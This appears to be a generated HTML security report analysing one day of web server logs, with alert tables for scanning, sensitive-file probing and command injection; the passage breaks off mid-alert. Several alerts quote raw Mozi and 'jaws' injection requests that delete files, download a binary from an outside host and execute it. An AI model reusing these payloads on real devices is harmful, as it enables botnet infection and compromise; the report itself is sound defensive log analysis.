@@ -1,0 +1,483 @@
+<!doctype html>
+<html lang="zh-CN"><head><meta charset="utf-8">
+<title>Web 日志安全分析报告 - hp-2026-12-11.log</title>
+<style>
+body{font-family:-apple-system,"Segoe UI","Microsoft YaHei",sans-serif;max-width:960px;margin:40px auto;padding:0 20px;color:#2C2C2A;line-height:1.7;background:#fff}
+h1{font-size:22px;font-weight:500;border-bottom:2px solid #E24B4A;padding-bottom:10px}
+h2{font-size:16px;font-weight:500;margin-top:32px}
+table{border-collapse:collapse;width:100%;font-size:13px}
+td,th{border:1px solid #D3D1C7;padding:8px 12px;text-align:left}
+th{background:#F1EFE8;font-weight:500}
+.item{border:1px solid #D3D1C7;border-radius:8px;padding:14px;margin:12px 0}
+.head{display:flex;gap:10px;align-items:center;font-size:13px;flex-wrap:wrap}
+.cat{font-weight:500}
+.sev{color:#fff;border-radius:4px;padding:1px 8px;font-size:12px}
+.ip{font-family:ui-monospace,Consolas,monospace}
+.time{color:#888780;font-size:12px;margin-left:auto}
+.reason{font-size:13px;color:#5F5E5A;margin:8px 0}
+pre.raw{background:#F1EFE8;padding:10px;border-radius:6px;font-size:12px;overflow-x:auto;white-space:pre-wrap;word-break:break-all}
+.ai{background:#E6F1FB;border-left:3px solid #378ADD;padding:10px;font-size:13px;white-space:pre-wrap;border-radius:0 6px 6px 0}
+ul{font-size:13px;color:#5F5E5A}
+/* 打印/导出 PDF：去掉外边距，条目不要从中间断开 */
+@media print{
+  @page{margin:16mm 14mm}
+  body{max-width:none;margin:0;padding:0}
+  .item,.ai,pre.raw{break-inside:avoid;page-break-inside:avoid}
+  h2{break-after:avoid;page-break-after:avoid}
+  tr{break-inside:avoid}
+}
+</style></head><body>
+<h1>Web 日志安全分析报告</h1>
+<p style="color:#888780;font-size:13px">源文件：hp-2026-12-11.log</p>
+<h2>一、概览</h2>
+<table><tbody><tr><td>日志文件</td><td>hp-2026-12-11.log</td></tr>
+<tr><td>解析成功行数</td><td>723</td></tr>
+<tr><td>解析失败行数</td><td>0（0.00%）</td></tr>
+<tr><td>跳过（无来源 IP）</td><td>0</td></tr>
+<tr><td>告警总数</td><td>43</td></tr>
+<tr><td>涉及攻击类型</td><td>扫描器指纹、敏感文件探测、目录扫描、命令注入、慢速目录探测、分布式扫描、协议误用探测</td></tr>
+<tr><td>严重 / 高危</td><td>4 / 0</td></tr>
+<tr><td>告警最多来源 IP</td><td>198.51.100.15（29 次）</td></tr>
+<tr><td>分析耗时</td><td>42 ms</td></tr></tbody></table>
+<h2>二、攻击类型分布</h2>
+<table><thead><tr><th>攻击类型</th><th>告警数</th></tr></thead><tbody><tr><td>扫描器指纹</td><td>16</td></tr>
+<tr><td>敏感文件探测</td><td>10</td></tr>
+<tr><td>目录扫描</td><td>8</td></tr>
+<tr><td>命令注入</td><td>4</td></tr>
+<tr><td>慢速目录探测</td><td>2</td></tr>
+<tr><td>分布式扫描</td><td>2</td></tr>
+<tr><td>协议误用探测</td><td>1</td></tr></tbody></table>
+<h2>三、告警明细</h2>
+<div class="item">
+  <div class="head">
+    <span class="cat">命令注入</span>
+    <span class="sev" style="background:#A32D2D">严重</span>
+    <span class="ip">198.51.100.45</span>
+    <span class="time">2026-12-11 20:54:38</span>
+  </div>
+  <div class="reason">命令分隔符后接系统命令，典型 RCE 探测（cmdi_sep）。归一化后的载荷：27;wget http://%s:%d/Mozi.m -O -&gt; /tmp/Mozi.m;chmod 777 /tmp/Mozi.m;/tmp/Mozi.m dlink.mips&#x27;$ HTTP/1.0</div>
+  <pre class="raw">198.51.100.45 - - [11/Dec/2026:20:54:38 +0800] &quot;27;wget%20http://%s:%d/Mozi.m%20-O%20-&gt;%20/tmp/Mozi.m;chmod%20777%20/tmp/Mozi.m;/tmp/Mozi.m%20dlink.mips%27$ HTTP/1.0&quot; 400 150 &quot;-&quot; &quot;-&quot; &quot;rt=0.466&quot; &quot;b=-&quot; &quot;port=80&quot;</pre>
+  
+</div><div class="item">
+  <div class="head">
+    <span class="cat">命令注入</span>
+    <span class="sev" style="background:#A32D2D">严重</span>
+    <span class="ip">203.0.113.28</span>
+    <span class="time">2026-12-11 15:59:45</span>
+  </div>
+  <div class="reason">命令分隔符后接系统命令，典型 RCE 探测（cmdi_sep）。归一化后的载荷：/setup.cgi?next_file=netgear.cfg&amp;todo=syscmd&amp;cmd=rm -rf /tmp/*;wget http://203.0.113.28:39155/Mozi.m -O /tmp/netgear;sh netgear&amp;curpath=/&amp;currentsetting.htm=1</div>
+  <pre class="raw">203.0.113.28 - - [11/Dec/2026:15:59:45 +0800] &quot;GET /setup.cgi?next_file=netgear.cfg&amp;todo=syscmd&amp;cmd=rm+-rf+/tmp/*;wget+http://203.0.113.28:39155/Mozi.m+-O+/tmp/netgear;sh+netgear&amp;curpath=/&amp;currentsetting.htm=1 HTTP/1.0&quot; 404 531 &quot;-&quot; &quot;-&quot; &quot;rt=0.000&quot; &quot;b=-&quot; &quot;port=80&quot;</pre>
+  
+</div><div class="item">
+  <div class="head">
+    <span class="cat">命令注入</span>
+    <span class="sev" style="background:#A32D2D">严重</span>
+    <span class="ip">192.0.2.83</span>
+    <span class="time">2026-12-11 04:33:18</span>
+  </div>
+  <div class="reason">命令分隔符后接系统命令，典型 RCE 探测（cmdi_sep）。归一化后的载荷：/shell?cd /tmp;rm -rf *;wget 203.0.113.145/jaws;sh /tmp/jaws</div>
+  <pre class="raw">192.0.2.83 - - [11/Dec/2026:04:33:18 +0800] &quot;GET /shell?cd+/tmp;rm+-rf+*;wget+203.0.113.145/jaws;sh+/tmp/jaws HTTP/1.1&quot; 404 531 &quot;-&quot; &quot;Hello, world&quot; &quot;rt=0.000&quot; &quot;b=-&quot; &quot;port=80&quot;</pre>
+  
+</div><div class="item">
+  <div class="head">
+    <span class="cat">命令注入</span>
+    <span class="sev" style="background:#A32D2D">严重</span>
+    <span class="ip">203.0.113.244</span>
+    <span class="time">2026-12-11 02:37:24</span>
+  </div>
+  <div class="reason">命令分隔符后接系统命令，典型 RCE 探测（cmdi_sep）。归一化后的载荷：/shell?cd /tmp;rm -rf *;wget 203.0.113.145/jaws;sh /tmp/jaws</div>
+  <pre class="raw">203.0.113.244 - - [11/Dec/2026:02:37:24 +0800] &quot;GET /shell?cd+/tmp;rm+-rf+*;wget+203.0.113.145/jaws;sh+/tmp/jaws HTTP/1.1&quot; 404 531 &quot;-&quot; &quot;Hello, world&quot; &quot;rt=0.000&quot; &quot;b=-&quot; &quot;port=80&quot;</pre>
+  
+</div><div class="item">
+  <div class="head">
+    <span class="cat">敏感文件探测</span>
+    <span class="sev" style="background:#BA7517">中</span>
+    <span class="ip">198.51.100.15</span>
+    <span class="time">2026-12-11 18:13:52</span>
+  </div>
+  <div class="reason">配置/凭据文件，命中即高价值（sens_env）。归一化后的载荷：/.env.prod（同类共 27 次，涉及 27 个路径：/.env.prod、/database.sql、/.env.production、/.git/config.personal 等 27 个；12-11 18:13:14 ~ 12-11 18:13:52）</div>
+  <pre class="raw">198.51.100.15 - - [11/Dec/2026:18:13:52 +0800] &quot;GET /config.json HTTP/1.1&quot; 404 455 &quot;-&quot; &quot;Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36&quot; &quot;rt=0.000&quot; &quot;b=-&quot; &quot;port=80&quot;</pre>
+  
+</div><div class="item">
+  <div class="head">
+    <span class="cat">敏感文件探测</span>
+    <span class="sev" style="background:#BA7517">中</span>
+    <span class="ip">198.51.100.168</span>
+    <span class="time">2026-12-11 22:31:16</span>
+  </div>
+  <div class="reason">版本库目录可被还原出全部源码（sens_vcs）。归一化后的载荷：/.git/HEAD（同类共 24 次，涉及 21 个路径：/.git/HEAD、/.git/info/exclude、/.git/COMMIT_EDITMSG、/.git/description 等 21 个；12-11 07:57:58 ~ 12-11 22:31:16）</div>
+  <pre class="raw">198.51.100.168 - - [11/Dec/2026:22:31:16 +0800] &quot;GET /.git/refs/heads/trunk HTTP/1.1&quot; 404 531 &quot;-&quot; &quot;gitdump/1.0&quot; &quot;rt=0.000&quot; &quot;b=-&quot; &quot;port=80&quot;</pre>
+  
+</div><div class="item">
+  <div class="head">
+    <span class="cat">敏感文件探测</span>
+    <span class="sev" style="background:#BA7517">中</span>
+    <span class="ip">198.51.100.186</span>
+    <span class="time">2026-12-11 23:57:36</span>
+  </div>
+  <div class="reason">版本库目录可被还原出全部源码（sens_vcs）。归一化后的载荷：/src/.git/config（同类共 8 次，涉及 8 个路径：/src/.git/config、/dev/.git/config、/backend/.git/config、/admin/.git/config 等 8 个；12-11 23:57:34 ~ 12-11 23:57:36）</div>
+  <pre class="raw">198.51.100.186 - - [11/Dec/2026:23:57:36 +0800] &quot;GET /web/.git/config HTTP/1.1&quot; 404 455 &quot;-&quot; &quot;Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36&quot; &quot;rt=0.000&quot; &quot;b=-&quot; &quot;port=80&quot;</pre>
+  
+</div><div class="item">
+  <div class="head">
+    <span class="cat">敏感文件探测</span>
+    <span class="sev" style="background:#BA7517">中</span>
+    <span class="ip">192.0.2.52</span>
+    <span class="time">2026-12-11 13:15:39</span>
+  </div>
+  <div class="reason">备份包泄露，是实战中拿源码最省事的路子（sens_backup）。归一化后的载荷：/backup.zip（同类共 8 次，涉及 8 个路径：/backup.zip、/site.zip、/www.zip、/web.zip 等 8 个；12-11 13:14:02 ~ 12-11 13:15:39）</div>
+  <pre class="raw">192.0.2.52 - - [11/Dec/2026:13:15:39 +0800] &quot;GET /backup.sql.zip HTTP/1.1&quot; 404 531 &quot;-&quot; &quot;Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/123.0.0.0 Safari/537.36&quot; &quot;rt=0.000&quot; &quot;b=-&quot; &quot;port=80&quot;</pre>
+  
+</div><div class="item">
+  <div class="head">
+    <span class="cat">敏感文件探测</span>
+    <span class="sev" style="background:#BA7517">中</span>
+    <span class="ip">192.0.2.81</span>
+    <span class="time">2026-12-11 08:07:34</span>
+  </div>
+  <div class="reason">配置/凭据文件，命中即高价值（sens_env）。归一化后的载荷：/.env（同类共 2 次，涉及 2 个路径：/.env、/.git/config；12-11 02:13:34 ~ 12-11 08:07:34）</div>
+  <pre class="raw">192.0.2.81 - - [11/Dec/2026:08:07:34 +0800] &quot;GET /.git/config HTTP/1.1&quot; 200 325 &quot;-&quot; &quot;Mozilla/5.0 (Windows; U; Windows NT 6.1; en-US) AppleWebKit/533.19.4 (KHTML, like Gecko) Version/5.0.2 Safari/533.18.5&quot; &quot;rt=0.000&quot; &quot;b=-&quot; &quot;port=80&quot;</pre>
+  
+</div><div class="item">
+  <div class="head">
+    <span class="cat">目录扫描</span>
+    <span class="sev" style="background:#BA7517">中</span>
+    <span class="ip">198.51.100.186</span>
+    <span class="time">2026-12-11 23:57:36</span>
+  </div>
+  <div class="reason">60 秒内产生 8 次 404，涉及 8 个不同路径（判定档位：请求量异常），符合目录爆破特征</div>
+  <pre class="raw">198.51.100.186 - - [11/Dec/2026:23:57:36 +0800] &quot;GET /web/.git/config HTTP/1.1&quot; 404 455 &quot;-&quot; &quot;Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36&quot; &quot;rt=0.000&quot; &quot;b=-&quot; &quot;port=80&quot;</pre>
+  
+</div><div class="item">
+  <div class="head">
+    <span class="cat">扫描器指纹</span>
+    <span class="sev" style="background:#BA7517">中</span>
+    <span class="ip">203.0.113.138</span>
+    <span class="time">2026-12-11 23:30:50</span>
+  </div>
+  <div class="reason">User-Agent 暴露自动化工具特征：zgrab（ZMap 项目的应用层探测器，常与 masscan 配合使用；同类请求已合并）</div>
+  <pre class="raw">203.0.113.138 - - [11/Dec/2026:23:30:50 +0800] &quot;GET /developmentserver/metadatauploader HTTP/1.1&quot; 404 455 &quot;-&quot; &quot;Mozilla/5.0 zgrab/0.x&quot; &quot;rt=0.000&quot; &quot;b=-&quot; &quot;port=80&quot;</pre>
+  
+</div><div class="item">
+  <div class="head">
+    <span class="cat">敏感文件探测</span>
+    <span class="sev" style="background:#BA7517">中</span>
+    <span class="ip">192.0.2.195</span>
+    <span class="time">2026-12-11 22:38:28</span>
+  </div>
+  <div class="reason">配置/凭据文件，命中即高价值（sens_env）。归一化后的载荷：/.env</div>
+  <pre class="raw">192.0.2.195 - - [11/Dec/2026:22:38:28 +0800] &quot;GET /.env HTTP/1.1&quot; 200 827 &quot;-&quot; &quot;Mozilla/5.0 (Macintosh; Intel Mac OS X 10_14_5) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/12.1.1 Safari/605.1.15&quot; &quot;rt=0.000&quot; &quot;b=-&quot; &quot;port=80&quot;</pre>
+  
+</div><div class="item">
+  <div class="head">
+    <span class="cat">慢速目录探测</span>
+    <span class="sev" style="background:#BA7517">中</span>
+    <span class="ip">198.51.100.168</span>
+    <span class="time">2026-12-11 22:31:14</span>
+  </div>
+  <div class="reason">30 分钟内 15 次 4xx（401×0 / 403×0 / 404×15），涉及 15 个不同路径，符合被拦截后的慢速路径探测</div>
+  <pre class="raw">198.51.100.168 - - [11/Dec/2026:22:31:14 +0800] &quot;GET /.git/refs/heads/master HTTP/1.1&quot; 404 531 &quot;-&quot; &quot;gitdump/1.0&quot; &quot;rt=0.000&quot; &quot;b=-&quot; &quot;port=80&quot;</pre>
+  
+</div><div class="item">
+  <div class="head">
+    <span class="cat">目录扫描</span>
+    <span class="sev" style="background:#BA7517">中</span>
+    <span class="ip">198.51.100.168</span>
+    <span class="time">2026-12-11 22:31:13</span>
+  </div>
+  <div class="reason">60 秒内产生 8 次 404，涉及 8 个不同路径（判定档位：请求量异常），符合目录爆破特征</div>
+  <pre class="raw">198.51.100.168 - - [11/Dec/2026:22:31:13 +0800] &quot;GET /.git/info/refs HTTP/1.1&quot; 404 531 &quot;-&quot; &quot;gitdump/1.0&quot; &quot;rt=0.000&quot; &quot;b=-&quot; &quot;port=80&quot;</pre>
+  
+</div><div class="item">
+  <div class="head">
+    <span class="cat">扫描器指纹</span>
+    <span class="sev" style="background:#BA7517">中</span>
+    <span class="ip">198.51.100.115</span>
+    <span class="time">2026-12-11 22:16:46</span>
+  </div>
+  <div class="reason">User-Agent 暴露自动化工具特征：ForestEngine（测绘/资产发现引擎，行为接近爬虫但目标明确；同类请求已合并）</div>
+  <pre class="raw">198.51.100.115 - - [11/Dec/2026:22:16:46 +0800] &quot;GET / HTTP/1.1&quot; 200 2714 &quot;-&quot; &quot;Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/137.0.0.0 Safari/537.36 ForestEngine/1.0 (+https://forestengine.net/#opt-out)&quot; &quot;rt=0.000&quot; &quot;b=-&quot; &quot;port=80&quot;</pre>
+  
+</div><div class="item">
+  <div class="head">
+    <span class="cat">目录扫描</span>
+    <span class="sev" style="background:#BA7517">中</span>
+    <span class="ip">192.0.2.35</span>
+    <span class="time">2026-12-11 20:14:27</span>
+  </div>
+  <div class="reason">60 秒内产生 5 次 404，涉及 5 个不同路径（判定档位：路径分散），符合目录爆破特征</div>
+  <pre class="raw">192.0.2.35 - - [11/Dec/2026:20:14:27 +0800] &quot;GET /sse HTTP/1.1&quot; 404 455 &quot;-&quot; &quot;Mozilla/5.0 (compatible; Infrawatch/1.0; +https://infrawat.ch/)&quot; &quot;rt=0.000&quot; &quot;b=-&quot; &quot;port=80&quot;</pre>
+  
+</div><div class="item">
+  <div class="head">
+    <span class="cat">目录扫描</span>
+    <span class="sev" style="background:#BA7517">中</span>
+    <span class="ip">203.0.113.72</span>
+    <span class="time">2026-12-11 19:46:58</span>
+  </div>
+  <div class="reason">60 秒内产生 8 次 404，涉及 8 个不同路径（判定档位：请求量异常），符合目录爆破特征</div>
+  <pre class="raw">203.0.113.72 - - [11/Dec/2026:19:46:58 +0800] &quot;GET /login.jsp HTTP/1.1&quot; 404 455 &quot;-&quot; &quot;Mozilla/5.0 (compatible; GenomeCrawlerd/1.0; +https://www.nokia.com/genomecrawler)&quot; &quot;rt=0.000&quot; &quot;b=-&quot; &quot;port=80&quot;</pre>
+  
+</div><div class="item">
+  <div class="head">
+    <span class="cat">敏感文件探测</span>
+    <span class="sev" style="background:#BA7517">中</span>
+    <span class="ip">203.0.113.91</span>
+    <span class="time">2026-12-11 19:06:33</span>
+  </div>
+  <div class="reason">配置/凭据文件，命中即高价值（sens_env）。归一化后的载荷：/.env</div>
+  <pre class="raw">203.0.113.91 - - [11/Dec/2026:19:06:33 +0800] &quot;GET /.env HTTP/1.1&quot; 200 827 &quot;-&quot; &quot;Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/81.0.4044.129 Safari/537.36&quot; &quot;rt=0.000&quot; &quot;b=-&quot; &quot;port=80&quot;</pre>
+  
+</div><div class="item">
+  <div class="head">
+    <span class="cat">慢速目录探测</span>
+    <span class="sev" style="background:#BA7517">中</span>
+    <span class="ip">198.51.100.15</span>
+    <span class="time">2026-12-11 18:13:10</span>
+  </div>
+  <div class="reason">30 分钟内 15 次 4xx（401×0 / 403×0 / 404×15），涉及 15 个不同路径，符合被拦截后的慢速路径探测</div>
+  <pre class="raw">198.51.100.15 - - [11/Dec/2026:18:13:10 +0800] &quot;GET /stats.json HTTP/1.1&quot; 404 455 &quot;-&quot; &quot;Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36&quot; &quot;rt=0.000&quot; &quot;b=-&quot; &quot;port=80&quot;</pre>
+  
+</div><div class="item">
+  <div class="head">
+    <span class="cat">目录扫描</span>
+    <span class="sev" style="background:#BA7517">中</span>
+    <span class="ip">198.51.100.15</span>
+    <span class="time">2026-12-11 18:13:03</span>
+  </div>
+  <div class="reason">60 秒内产生 8 次 404，涉及 8 个不同路径（判定档位：请求量异常），符合目录爆破特征</div>
+  <pre class="raw">198.51.100.15 - - [11/Dec/2026:18:13:03 +0800] &quot;GET /_next/routes-manifest.json HTTP/1.1&quot; 404 455 &quot;-&quot; &quot;Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36&quot; &quot;rt=0.000&quot; &quot;b=-&quot; &quot;port=80&quot;</pre>
+  
+</div><div class="item">
+  <div class="head">
+    <span class="cat">扫描器指纹</span>
+    <span class="sev" style="background:#BA7517">中</span>
+    <span class="ip">203.0.113.149</span>
+    <span class="time">2026-12-11 18:01:42</span>
+  </div>
+  <div class="reason">User-Agent 暴露自动化工具特征：zgrab（ZMap 项目的应用层探测器，常与 masscan 配合使用；同类请求已合并）</div>
+  <pre class="raw">203.0.113.149 - - [11/Dec/2026:18:01:42 +0800] &quot;GET / HTTP/1.1&quot; 200 2714 &quot;-&quot; &quot;Mozilla/5.0 zgrab/0.x&quot; &quot;rt=0.000&quot; &quot;b=-&quot; &quot;port=80&quot;</pre>
+  
+</div><div class="item">
+  <div class="head">
+    <span class="cat">扫描器指纹</span>
+    <span class="sev" style="background:#BA7517">中</span>
+    <span class="ip">198.51.100.21</span>
+    <span class="time">2026-12-11 17:25:28</span>
+  </div>
+  <div class="reason">User-Agent 暴露自动化工具特征：Nmap（端口与服务识别；同类请求已合并）</div>
+  <pre class="raw">198.51.100.21 - - [11/Dec/2026:17:25:28 +0800] &quot;GET /nmaplowercheck1796981128 HTTP/1.1&quot; 404 531 &quot;-&quot; &quot;Mozilla/5.0 (compatible; Nmap Scripting Engine; https://nmap.org/book/nse.html)&quot; &quot;rt=0.000&quot; &quot;b=-&quot; &quot;port=80&quot;</pre>
+  
+</div><div class="item">
+  <div class="head">
+    <span class="cat">扫描器指纹</span>
+    <span class="sev" style="background:#BA7517">中</span>
+    <span class="ip">198.51.100.131</span>
+    <span class="time">2026-12-11 16:43:11</span>
+  </div>
+  <div class="reason">User-Agent 暴露自动化工具特征：FlowIQLabsBot（测绘类爬虫，批量探测公网 HTTP 服务指纹；同类请求已合并）</div>
+  <pre class="raw">198.51.100.131 - - [11/Dec/2026:16:43:11 +0800] &quot;GET / HTTP/1.1&quot; 200 5512 &quot;-&quot; &quot;Mozilla/5.0 (compatible; FlowIQLabsBot/1.0; +https://flowiq-labs.com/scanning-info)&quot; &quot;rt=0.000&quot; &quot;b=-&quot; &quot;port=80&quot;</pre>
+  
+</div><div class="item">
+  <div class="head">
+    <span class="cat">扫描器指纹</span>
+    <span class="sev" style="background:#BA7517">中</span>
+    <span class="ip">198.51.100.223</span>
+    <span class="time">2026-12-11 15:18:11</span>
+  </div>
+  <div class="reason">User-Agent 暴露自动化工具特征：zgrab（ZMap 项目的应用层探测器，常与 masscan 配合使用；同类请求已合并）</div>
+  <pre class="raw">198.51.100.223 - - [11/Dec/2026:15:18:11 +0800] &quot;GET /portal/redlion HTTP/1.1&quot; 404 455 &quot;-&quot; &quot;Mozilla/5.0 zgrab/0.x&quot; &quot;rt=0.000&quot; &quot;b=-&quot; &quot;port=80&quot;</pre>
+  
+</div><div class="item">
+  <div class="head">
+    <span class="cat">扫描器指纹</span>
+    <span class="sev" style="background:#BA7517">中</span>
+    <span class="ip">192.0.2.92</span>
+    <span class="time">2026-12-11 13:33:10</span>
+  </div>
+  <div class="reason">User-Agent 暴露自动化工具特征：zgrab（ZMap 项目的应用层探测器，常与 masscan 配合使用；同类请求已合并）</div>
+  <pre class="raw">192.0.2.92 - - [11/Dec/2026:13:33:10 +0800] &quot;GET / HTTP/1.1&quot; 200 2714 &quot;-&quot; &quot;Mozilla/5.0 zgrab/0.x&quot; &quot;rt=0.000&quot; &quot;b=-&quot; &quot;port=80&quot;</pre>
+  
+</div><div class="item">
+  <div class="head">
+    <span class="cat">目录扫描</span>
+    <span class="sev" style="background:#BA7517">中</span>
+    <span class="ip">192.0.2.52</span>
+    <span class="time">2026-12-11 13:15:37</span>
+  </div>
+  <div class="reason">60 秒内产生 8 次 404，涉及 8 个不同路径（判定档位：请求量异常），符合目录爆破特征</div>
+  <pre class="raw">192.0.2.52 - - [11/Dec/2026:13:15:37 +0800] &quot;GET /db.zip HTTP/1.1&quot; 404 531 &quot;-&quot; &quot;Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/123.0.0.0 Safari/537.36&quot; &quot;rt=0.000&quot; &quot;b=-&quot; &quot;port=80&quot;</pre>
+  
+</div><div class="item">
+  <div class="head">
+    <span class="cat">敏感文件探测</span>
+    <span class="sev" style="background:#BA7517">中</span>
+    <span class="ip">203.0.113.40</span>
+    <span class="time">2026-12-11 12:44:49</span>
+  </div>
+  <div class="reason">配置/凭据文件，命中即高价值（sens_env）。归一化后的载荷：/.env</div>
+  <pre class="raw">203.0.113.40 - - [11/Dec/2026:12:44:49 +0800] &quot;GET /.env HTTP/1.1&quot; 200 827 &quot;-&quot; &quot;Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/81.0.4044.129 Safari/537.36&quot; &quot;rt=0.000&quot; &quot;b=-&quot; &quot;port=80&quot;</pre>
+  
+</div><div class="item">
+  <div class="head">
+    <span class="cat">目录扫描</span>
+    <span class="sev" style="background:#BA7517">中</span>
+    <span class="ip">203.0.113.136</span>
+    <span class="time">2026-12-11 11:36:19</span>
+  </div>
+  <div class="reason">60 秒内产生 5 次 404，涉及 5 个不同路径（判定档位：路径分散），符合目录爆破特征</div>
+  <pre class="raw">203.0.113.136 - - [11/Dec/2026:11:36:19 +0800] &quot;GET /cgi-bin/home.tcl HTTP/1.1&quot; 404 531 &quot;-&quot; &quot;Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/127.0.0.0 Safari/537.36&quot; &quot;rt=0.000&quot; &quot;b=-&quot; &quot;port=80&quot;</pre>
+  
+</div><div class="item">
+  <div class="head">
+    <span class="cat">扫描器指纹</span>
+    <span class="sev" style="background:#BA7517">中</span>
+    <span class="ip">203.0.113.144</span>
+    <span class="time">2026-12-11 10:15:47</span>
+  </div>
+  <div class="reason">User-Agent 暴露自动化工具特征：ForestEngine（测绘/资产发现引擎，行为接近爬虫但目标明确；同类请求已合并）</div>
+  <pre class="raw">203.0.113.144 - - [11/Dec/2026:10:15:47 +0800] &quot;GET / HTTP/1.1&quot; 200 2714 &quot;-&quot; &quot;Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/137.0.0.0 Safari/537.36 ForestEngine/1.0 (+https://forestengine.net/#opt-out)&quot; &quot;rt=0.000&quot; &quot;b=-&quot; &quot;port=80&quot;</pre>
+  
+</div><div class="item">
+  <div class="head">
+    <span class="cat">扫描器指纹</span>
+    <span class="sev" style="background:#BA7517">中</span>
+    <span class="ip">192.0.2.56</span>
+    <span class="time">2026-12-11 09:32:16</span>
+  </div>
+  <div class="reason">User-Agent 暴露自动化工具特征：zgrab（ZMap 项目的应用层探测器，常与 masscan 配合使用；同类请求已合并）</div>
+  <pre class="raw">192.0.2.56 - - [11/Dec/2026:09:32:16 +0800] &quot;GET /aaa9 HTTP/1.1&quot; 404 455 &quot;-&quot; &quot;Mozilla/5.0 zgrab/0.x&quot; &quot;rt=0.000&quot; &quot;b=-&quot; &quot;port=80&quot;</pre>
+  
+</div><div class="item">
+  <div class="head">
+    <span class="cat">协议误用探测</span>
+    <span class="sev" style="background:#BA7517">中</span>
+    <span class="ip">198.51.100.191</span>
+    <span class="time">2026-12-11 08:14:13</span>
+  </div>
+  <div class="reason">300 秒内 3 次；状态码 [400]；首字节 0x16（TLS Handshake），判断为对明文端口发起 HTTPS 请求；UA：-</div>
+  <pre class="raw">198.51.100.191 - - [11/Dec/2026:08:14:13 +0800] &quot;\x16\x03\x01\x00\xD3\x01\x00\x00\xCF\x03\x03F\xF5iX\xCC1\xA0\xF7U\x8E\x5C\x82\x04`R\xFF\xEET\xD9\x1E\x1Fv\xF5\xFCn3\xC6\x15\x00\x81\x12\xB4\x00\x008\xC0,\xC00\x00\x9F\xCC\xA9\xCC\xA8\xCC\xAA\xC0+\xC0/\x00\x9E\xC0$\xC0(\x00k\xC0#\xC0&#x27;\x00g\xC0&quot; 400 150 &quot;-&quot; &quot;-&quot; &quot;rt=0.225&quot; &quot;b=-&quot; &quot;port=80&quot;</pre>
+  
+</div><div class="item">
+  <div class="head">
+    <span class="cat">目录扫描</span>
+    <span class="sev" style="background:#BA7517">中</span>
+    <span class="ip">192.0.2.138</span>
+    <span class="time">2026-12-11 07:01:13</span>
+  </div>
+  <div class="reason">60 秒内产生 5 次 404，涉及 5 个不同路径（判定档位：路径分散），符合目录爆破特征</div>
+  <pre class="raw">192.0.2.138 - - [11/Dec/2026:07:01:13 +0800] &quot;GET /sse HTTP/1.1&quot; 404 455 &quot;-&quot; &quot;Mozilla/5.0 (compatible; Infrawatch/1.0; +https://infrawat.ch/)&quot; &quot;rt=0.000&quot; &quot;b=-&quot; &quot;port=80&quot;</pre>
+  
+</div><div class="item">
+  <div class="head">
+    <span class="cat">扫描器指纹</span>
+    <span class="sev" style="background:#BA7517">中</span>
+    <span class="ip">203.0.113.232</span>
+    <span class="time">2026-12-11 06:52:21</span>
+  </div>
+  <div class="reason">User-Agent 暴露自动化工具特征：paloaltonetworks（自动化工具特征；同类请求已合并）</div>
+  <pre class="raw">203.0.113.232 - - [11/Dec/2026:06:52:21 +0800] &quot;GET / HTTP/1.0&quot; 200 5512 &quot;-&quot; &quot;Hello from Palo Alto Networks, find out more about our scans in https://docs-cortex.paloaltonetworks.com/r/1/Cortex-Xpanse/Scanning-activity&quot; &quot;rt=0.000&quot; &quot;b=-&quot; &quot;port=80&quot;</pre>
+  
+</div><div class="item">
+  <div class="head">
+    <span class="cat">敏感文件探测</span>
+    <span class="sev" style="background:#BA7517">中</span>
+    <span class="ip">192.0.2.2</span>
+    <span class="time">2026-12-11 05:50:34</span>
+  </div>
+  <div class="reason">版本库目录可被还原出全部源码（sens_vcs）。归一化后的载荷：/.git/config</div>
+  <pre class="raw">192.0.2.2 - - [11/Dec/2026:05:50:34 +0800] &quot;GET /.git/config HTTP/1.1&quot; 200 325 &quot;-&quot; &quot;Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/130.0.0.0 Safari/537.36&quot; &quot;rt=0.000&quot; &quot;b=-&quot; &quot;port=80&quot;</pre>
+  
+</div><div class="item">
+  <div class="head">
+    <span class="cat">扫描器指纹</span>
+    <span class="sev" style="background:#BA7517">中</span>
+    <span class="ip">192.0.2.192</span>
+    <span class="time">2026-12-11 05:12:52</span>
+  </div>
+  <div class="reason">User-Agent 暴露自动化工具特征：zgrab（ZMap 项目的应用层探测器，常与 masscan 配合使用；同类请求已合并）</div>
+  <pre class="raw">192.0.2.192 - - [11/Dec/2026:05:12:52 +0800] &quot;GET / HTTP/1.1&quot; 200 2714 &quot;-&quot; &quot;Mozilla/5.0 zgrab/0.x&quot; &quot;rt=0.000&quot; &quot;b=-&quot; &quot;port=80&quot;</pre>
+  
+</div><div class="item">
+  <div class="head">
+    <span class="cat">分布式扫描</span>
+    <span class="sev" style="background:#BA7517">中</span>
+    <span class="ip">203.0.113.124</span>
+    <span class="time">2026-12-11 04:15:04</span>
+  </div>
